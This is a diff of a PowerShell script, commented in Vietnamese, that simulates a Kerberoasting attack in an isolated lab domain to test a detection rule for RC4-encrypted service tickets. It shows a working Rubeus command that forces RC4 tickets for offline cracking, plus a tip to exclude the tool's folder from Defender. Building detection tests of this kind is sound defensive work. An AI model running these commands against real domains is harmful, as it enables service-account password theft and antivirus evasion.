@@ -4,20 +4,10 @@
     Kich ban 2A (DEFAULT / loud): Kerberoasting ha cap ma hoa RC4-HMAC (0x17) nham vao
     SVC_HIS_Database. Sinh Event ID 4769 voi TicketEncryptionType = 0x17 -> V1 (SC2-V1) bat.
 .NOTES
-    CHAY TRONG LAB CO LAP (clinic.local)
-    MITRE ATT&CK: T1558.003 (Kerberoasting).
-
-    Vi sao can Rubeus (doc ky trong README.md thu muc nay):
-    SVC_HIS_Database ho tro CA RC4 lan AES (xem Import-ClinicADUsers.ps1), nen client
-    Windows Server 2022 xin ve se MAC DINH nhan AES256 (0x12), KHONG phai 0x17. Muon ep
-    xuong 0x17 (de crack offline nhanh, va de V1 bat) phai dung /tgtdeleg cua Rubeus
-    (thu thuat GSS-API ep cap ve RC4). Native .NET KHONG ep duoc. KHONG dung /rc4opsec:
-    co nay LOC BO account da bat AES nen se bo qua dung SVC_HIS_Database -> khong sinh 0x17.
-
-    PHU THUOC CHUA CO: Rubeus.exe (GhostPack) KHONG nam trong repo, bootstrap KHONG tai ve.
-    Lay o: https://github.com/GhostPack/Rubeus (tai release hoac tu build), dat vao C:\Tools.
-    Nho Add-MpPreference -ExclusionPath "C:\Tools" vi Defender gan co Rubeus.
-    Co so 0x17 vs 0x12 va /tgtdeleg: xem docs/PROVENANCE_detection_rules.md va keep.md.
+    Lab co lap. MITRE: T1558.003. Chay trong ngu canh tai khoan da chiem (vd BS_BacSi001 @ WS01).
+    Can Rubeus /tgtdeleg de ep ve RC4 0x17 (tai khoan bat ca RC4+AES nen native .NET se nhan AES).
+    KHONG dung /rc4opsec (loc bo account da bat AES). Rubeus.exe (GhostPack) khong co trong repo,
+    tu lay o github.com/GhostPack/Rubeus dat vao C:\Tools. Chi tiet: xem README.md + docs/PROVENANCE_detection_rules.md.
 
     Chay trong ngu canh tai khoan da chiem (vi du BS_BacSi001 bi chiem o WS01).
 #>
@@ -40,9 +30,7 @@ $GtFile = "C:\ground_truth.csv"
 if (-not (Test-Path $GtFile)) { "timestamp,scenario,phase" | Set-Content -Path $GtFile -Encoding UTF8 }
 "$(Get-Date -Format 'o'),SC2-2A,START" | Add-Content -Path $GtFile
 
-# Chi dung /tgtdeleg de ha cap RC4 0x17 tren account co bat RC4. KHONG dung /rc4opsec
-# vi /rc4opsec loc BO cac account da bat AES (tuc la bo qua dung SVC_HIS_Database) -> khong sinh 0x17.
-# Kiem chung lai o Rubeus README truoc khi chay (muc kerberoast /tgtdeleg vs /rc4opsec).
+# /tgtdeleg ep RC4 0x17; KHONG dung /rc4opsec (loc bo account da bat AES -> bo qua SVC_HIS_Database).
 & $Rubeus kerberoast /tgtdeleg /spn:$Spn /nowrap | Out-Null
 
 "$(Get-Date -Format 'o'),SC2-2A,END" | Add-Content -Path $GtFile
